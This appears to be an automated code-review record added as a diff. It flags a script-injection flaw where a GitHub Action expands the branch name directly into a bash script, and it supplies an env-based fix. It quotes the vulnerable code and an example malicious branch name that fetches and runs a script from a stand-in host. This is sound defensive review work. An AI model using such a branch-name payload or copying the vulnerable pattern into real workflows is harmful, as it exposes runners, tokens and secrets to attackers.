@@ -1,0 +1,38 @@
+```yaml
+review:
+  estimated_effort_to_review_[1-5]: 2
+  relevant_tests: |
+    No
+  key_issues_to_review:
+    - relevant_file: |
+        action.yml
+      issue_header: |
+        Script Injection
+      issue_content: |
+        `${{ github.head_ref || github.ref_name }}` is expanded by the Actions runner straight into the bash script before the shell runs. Git branch names may contain `$`, `(`, `)`, backticks and `;`. A PR from a branch named like `$(curl -s evil.sh|sh)` runs arbitrary commands in the consumer's workflow, and the double quotes do not stop command substitution. The previous version passed these values through `env:` and avoided this. Pass them as environment variables and read them in the shell.
+      start_line: 61
+      end_line: 68
+      existing_code: |
+        run: |
+          refname="${{ github.head_ref || github.ref_name }}"
+          if [ -f "$GITHUB_OUTPUT" ]; then
+            echo "github-ref-name=${refname}" >> "$GITHUB_OUTPUT"
+          else
+            echo "::set-output name=github-ref-name::${refname}"
+          fi
+        shell: bash
+      improved_code: |
+        run: |
+          refname="${HEAD_REF:-$REF_NAME}"
+          if [ -f "$GITHUB_OUTPUT" ]; then
+            echo "github-ref-name=${refname}" >> "$GITHUB_OUTPUT"
+          else
+            echo "::set-output name=github-ref-name::${refname}"
+          fi
+        shell: bash
+        env:
+          HEAD_REF: ${{ github.head_ref }}
+          REF_NAME: ${{ github.ref_name }}
+  security_concerns: |
+    Command injection: the `get-github-ref-name` step interpolates `${{ github.head_ref || github.ref_name }}` directly into a `run:` script. An attacker who can open a PR from a branch with a crafted name, for example one containing `$(...)` or backticks, can execute arbitrary commands on the runner of any workflow that uses this action. This can expose `GITHUB_TOKEN` and secrets. Pass the values through `env:` instead.
+```
